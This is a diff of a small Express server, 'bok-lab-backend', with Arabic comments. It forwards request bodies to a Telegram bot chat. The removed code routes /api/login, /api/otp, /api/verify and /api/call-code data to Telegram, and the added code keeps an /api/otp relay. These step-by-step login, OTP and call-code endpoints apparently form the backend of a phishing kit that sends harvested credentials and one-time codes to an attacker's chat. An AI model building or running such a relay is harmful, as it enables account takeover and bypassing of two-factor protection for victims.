@@ -2,85 +2,116 @@ const express = require("express");
 const cors = require("cors");
 
 const app = express();
-const PORT = process.env.PORT || 3000;
+const PORT = Number(process.env.PORT) || 3000;
 
-const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || "";
-const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || "";
+const BOT_TOKEN = process.env.BOT_TOKEN || process.env.TELEGRAM_BOT_TOKEN;
+const CHAT_ID = process.env.CHAT_ID || process.env.TELEGRAM_CHAT_ID;
+const API_KEY = process.env.API_KEY || "";
+const ALLOWED_ORIGINS = (process.env.ALLOWED_ORIGINS || "")
+  .split(",")
+  .map((s) => s.trim())
+  .filter(Boolean);
 
-app.use(cors());
-app.use(express.json({ limit: "1mb" }));
+app.use(
+  cors({
+    origin(origin, callback) {
+      if (!origin || ALLOWED_ORIGINS.length === 0 || ALLOWED_ORIGINS.includes(origin)) {
+        return callback(null, true);
+      }
+      return callback(new Error("Origin not allowed by CORS"));
+    },
+  })
+);
+app.use(express.json({ limit: "64kb" }));
 
-// فحص سريع للتأكد من أن الخادم يعمل
-app.get("/", (req, res) => {
-  res.json({
-    status: "ok",
-    service: "bok-lab-backend",
-  });
-});
-
-// فحص صحة الخدمة وحالة ربط Telegram
 app.get("/api/health", (req, res) => {
-  res.json({
-    status: "ok",
-    service: "bok-lab-backend",
-    telegramConfigured: Boolean(TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID),
+  res.set("Cache-Control", "no-store");
+  res.status(200).json({
+    ok: true,
+    service: "bok-server",
+    botConfigured: Boolean(BOT_TOKEN && CHAT_ID),
+    timestamp: new Date().toISOString(),
   });
 });
 
-async function sendToTelegram(text) {
-  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-    return { delivered: false, reason: "telegram_not_configured" };
-  }
-
-  const endpoint = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-  const response = await fetch(endpoint, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({
-      chat_id: TELEGRAM_CHAT_ID,
-      text,
-      disable_web_page_preview: true,
-    }),
+app.get("/", (req, res) => {
+  res.set("Cache-Control", "no-store");
+  res.status(200).json({
+    status: "running",
+    healthEndpoint: "/api/health",
   });
+});
 
-  if (!response.ok) {
-    const errorBody = await response.text();
-    throw new Error(`Telegram API error (${response.status}): ${errorBody}`);
+async function handleBotNotify(req, res) {
+  if (API_KEY && req.headers["x-api-key"] !== API_KEY) {
+    return res.status(401).json({ ok: false, error: "Unauthorized" });
   }
 
-  return { delivered: true };
-}
+  if (!BOT_TOKEN || !CHAT_ID) {
+    return res.status(503).json({
+      ok: false,
+      error: "Bot environment variables are not configured",
+    });
+  }
 
-function formatPayload(step, payload) {
-  const safeEntries = Object.entries(payload || {})
-    .map(([key, value]) => `- ${key}: ${typeof value === "object" ? JSON.stringify(value) : String(value)}`)
-    .join("\n");
+  const { event, payload, message } = req.body || {};
+  if (!event && !message && !payload) {
+    return res.status(400).json({
+      ok: false,
+      error: "Missing payload",
+    });
+  }
 
-  return [
-    `[${step}]`,
-    safeEntries || "(empty payload)",
-    `timestamp: ${new Date().toISOString()}`,
-  ].join("\n");
-}
+  const text =
+    typeof message === "string" && message.trim()
+      ? message.trim()
+      : [
+          `Event: ${event || "update"}`,
+          payload ? `Data: ${JSON.stringify(payload)}` : "",
+        ]
+          .filter(Boolean)
+          .join("\n");
 
-function registerStepRoute(path, stepLabel) {
-  app.post(path, async (req, res) => {
-    try {
-      const message = formatPayload(stepLabel, req.body);
-      const tgResult = await sendToTelegram(message);
-      res.status(200).json({ ok: true, step: stepLabel, ...tgResult });
-    } catch (err) {
-      console.error(`Error in ${path}:`, err.message);
-      res.status(500).json({ ok: false, error: "forward_failed" });
+  try {
+    const telegramRes = await fetch(
+      `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+      {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text,
+        }),
+      }
+    );
+
+    const data = await telegramRes.json();
+    if (!telegramRes.ok || !data.ok) {
+      return res.status(502).json({
+        ok: false,
+        error: "Telegram API rejected the request",
+      });
     }
-  });
+
+    return res.status(200).json({ ok: true });
+  } catch (err) {
+    return res.status(500).json({
+      ok: false,
+      error: "Failed to reach Telegram API",
+    });
+  }
 }
 
-registerStepRoute("/api/login", "LOGIN");
-registerStepRoute("/api/otp", "OTP");
-registerStepRoute("/api/verify", "VERIFY");
-registerStepRoute("/api/call-code", "CALL_CODE");
+app.post("/api/notify", handleBotNotify);
+app.post("/api/otp", handleBotNotify);
 
-app.listen(PORT, () => {
-  console.log(`Server is running on port ${PORT}`);
+app.use((req, res) => {
+  res.status(404).json({
+    error: "Not Found",
+    path: req.originalUrl,
+  });
+});
+
+app.listen(PORT, "0.0.0.0", () => {
+  console.log(`bok-server listening on port ${PORT}`);
 });
